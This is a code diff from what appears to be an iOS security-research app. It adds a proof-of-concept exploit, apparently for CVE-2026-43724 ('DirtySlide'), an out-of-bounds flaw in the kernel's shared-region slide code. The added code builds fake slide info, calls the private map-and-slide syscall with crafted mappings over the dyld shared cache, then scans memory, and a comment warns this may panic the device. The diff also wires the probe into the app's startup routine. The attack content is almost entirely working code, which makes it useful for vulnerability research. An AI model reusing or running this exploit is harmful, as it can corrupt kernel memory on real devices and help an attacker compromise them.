@@ -1389,6 +1389,114 @@ static void groom_kaslr_probe(void)
     printf("[i] 43654g: groom leak done\n");
 }
 
+// ===== CVE-2026-43724 DirtySlide: vm_shared_region_slide_page_v5 OOB =====
+// Missing in-page bounds check in the v5 slide walk, reachable via
+// __shared_region_map_and_slide_2_np (syscall 536). Fixed in 18.7.10,
+// vulnerable on 18.7.8. Ported from khanhduytran0/DirtySlide minimal PoC.
+#define VM_PROT_ZF_LOCAL   0x10
+#define VM_PROT_SLIDE_LOC  0x20
+#define DS_PAGES           1024
+#define DS_TARGET_SIZE     ((uint64_t)DS_PAGES * 0x4000)
+
+typedef struct {
+    int sf_fd;
+    uint32_t sf_mappings_count;
+    uint32_t sf_slide;
+} ds_shared_file_np;
+
+typedef struct {
+    mach_vm_address_t sms_address;
+    mach_vm_size_t    sms_size;
+    mach_vm_offset_t  sms_file_offset;
+    user_addr_t       sms_slide_size;
+    user_addr_t       sms_slide_start;
+    vm_prot_t         sms_max_prot;
+    vm_prot_t         sms_init_prot;
+} ds_mapping_slide_np;
+
+typedef struct {
+    uint32_t version;
+    uint32_t page_size;
+    uint32_t page_starts_count;
+    uint32_t _unused_pad;
+    uint64_t value_add;
+    uint16_t page_starts[1024];
+} ds_slide_info5;
+
+extern int __shared_region_map_and_slide_2_np(uint32_t, const ds_shared_file_np *,
+                                              uint32_t, const ds_mapping_slide_np *);
+extern int __shared_region_check_np(uint64_t *);
+
+static ds_slide_info5 g_fake_slide_info __attribute__((used, aligned(0x4000)));
+
+static void ds_probe(void)
+{
+    printf("[i] 43724: DirtySlide probe start\n");
+    static const char *dsc_paths[] = {
+        "/System/Cryptexes/OS/System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64e",
+        "/System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64e",
+        "/System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64",
+        "/System/Cryptexes/OS/System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64",
+    };
+    int dscFd = -1;
+    for (int i = 0; i < 4; i++) {
+        dscFd = open(dsc_paths[i], O_RDONLY, 0);
+        if (dscFd >= 0) { printf("[i] 43724: dsc fd=%d path=%s\n", dscFd, dsc_paths[i]); break; }
+    }
+    if (dscFd < 0) { printf("[i] 43724: no dsc path opened errno=%d\n", errno); return; }
+
+    memset(&g_fake_slide_info, 0, sizeof(g_fake_slide_info));
+    g_fake_slide_info.version = 5;
+    g_fake_slide_info.page_size = 0x4000;
+    g_fake_slide_info.page_starts_count = 512 + 2;
+    g_fake_slide_info.value_add = 0x4141414141414141ULL;
+    for (int i = 0; i < 512; i++) g_fake_slide_info.page_starts[i] = 0x8000;
+
+    uint32_t numFiles = 2, mapsCount = 2;
+    ds_shared_file_np files[3];
+    ds_mapping_slide_np maps[3];
+    files[0] = (ds_shared_file_np){ -1, 1, 0 };
+    files[1] = (ds_shared_file_np){ dscFd, mapsCount, 0 };
+    maps[0] = (ds_mapping_slide_np){
+        .sms_address = 0x182000000,
+        .sms_size = 0x4000,
+        .sms_file_offset = (mach_vm_offset_t)&g_fake_slide_info,
+        .sms_slide_size = 0,
+        .sms_slide_start = 0,
+        .sms_max_prot = VM_PROT_READ | VM_PROT_WRITE,
+        .sms_init_prot = VM_PROT_READ | VM_PROT_WRITE,
+    };
+    for (uint64_t i = 0; i < mapsCount; i++) {
+        maps[i+1] = (ds_mapping_slide_np){
+            .sms_address = 0x180000000 + i * DS_TARGET_SIZE,
+            .sms_size = DS_TARGET_SIZE,
+            .sms_file_offset = 0,
+            .sms_slide_size = sizeof(ds_slide_info5),
+            .sms_slide_start = 0x182000000,
+            .sms_max_prot = VM_PROT_READ | VM_PROT_WRITE | VM_PROT_SLIDE_LOC,
+            .sms_init_prot = VM_PROT_READ | VM_PROT_WRITE | VM_PROT_ZF_LOCAL,
+        };
+    }
+
+    errno = 0;
+    int result = __shared_region_map_and_slide_2_np(numFiles, files, mapsCount + 1, maps);
+    printf("[i] 43724: map_and_slide result=%d errno=%d\n", result, errno);
+
+    uint64_t dscBase = 0;
+    int ckr = __shared_region_check_np(&dscBase);
+    printf("[i] 43724: shared_region_check kr=%d base=0x%llx\n", ckr, dscBase);
+
+    // bounded fault-scan like the reference PoC (may panic - that's the signal)
+    if (dscBase) {
+        int nz = 0;
+        for (uint64_t i = dscBase; i < dscBase + 0x400000 && nz < 32; i += 0x4000) {
+            uint64_t v = *(volatile uint64_t *)i;
+            if (v) { printf("[i] 43724: dsc[%llx] = 0x%llx\n", i - dscBase, v); nz++; }
+        }
+        printf("[i] 43724: scan done nz=%d - kernel alive\n", nz);
+    }
+}
+
 // ===== App shell =====
 @interface RootVC : UIViewController
 @end
@@ -1444,6 +1552,7 @@ static void groom_kaslr_probe(void)
     printf("[i] AVETest: ipv6 28972 sweep starting\n");
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         oursword_open_log();
+        ds_probe();
         iohid_prop_probe();
         iohid_uc_scan();
         mount_probe();
